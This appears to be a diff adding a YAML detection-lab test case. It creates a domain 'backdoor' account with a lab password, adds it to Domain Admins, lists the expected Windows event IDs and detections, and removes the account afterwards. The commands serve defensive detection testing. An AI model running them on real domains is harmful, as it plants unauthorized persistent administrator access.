@@ -1,0 +1,31 @@
+id: ADLAB-007
+name: Backdoor Account Created and Added to a Privileged Group
+technique: T1136.002
+secondary_techniques:
+  - T1098
+tactic: persistence
+tool: PowerShell Active Directory module / net.exe
+objective: Create a new domain user and add it to a privileged group, then confirm both account-manipulation detections on the domain controller.
+destructive: false
+commands:
+  - runner: powershell
+    command: New-ADUser -Name "ADLAB-Backdoor" -SamAccountName "adlab-backdoor" -AccountPassword (ConvertTo-SecureString "LabPassword123!" -AsPlainText -Force) -Enabled $true
+  - runner: powershell
+    command: Add-ADGroupMember -Identity "Domain Admins" -Members "adlab-backdoor"
+  - runner: powershell
+    command: net group "Domain Admins" adlab-backdoor /add /domain
+expected_telemetry:
+  - source: Windows Security
+    event_id: 4720
+    notes: User account adlab-backdoor created
+  - source: Windows Security
+    event_id: 4728
+    notes: adlab-backdoor added to the global group Domain Admins
+detections:
+  - new_domain_account_created
+  - privileged_group_member_added
+cleanup:
+  - Remove-ADUser -Identity "adlab-backdoor" -Confirm:$false
+references:
+  - https://attack.mitre.org/techniques/T1136/002/
+  - https://attack.mitre.org/techniques/T1098/
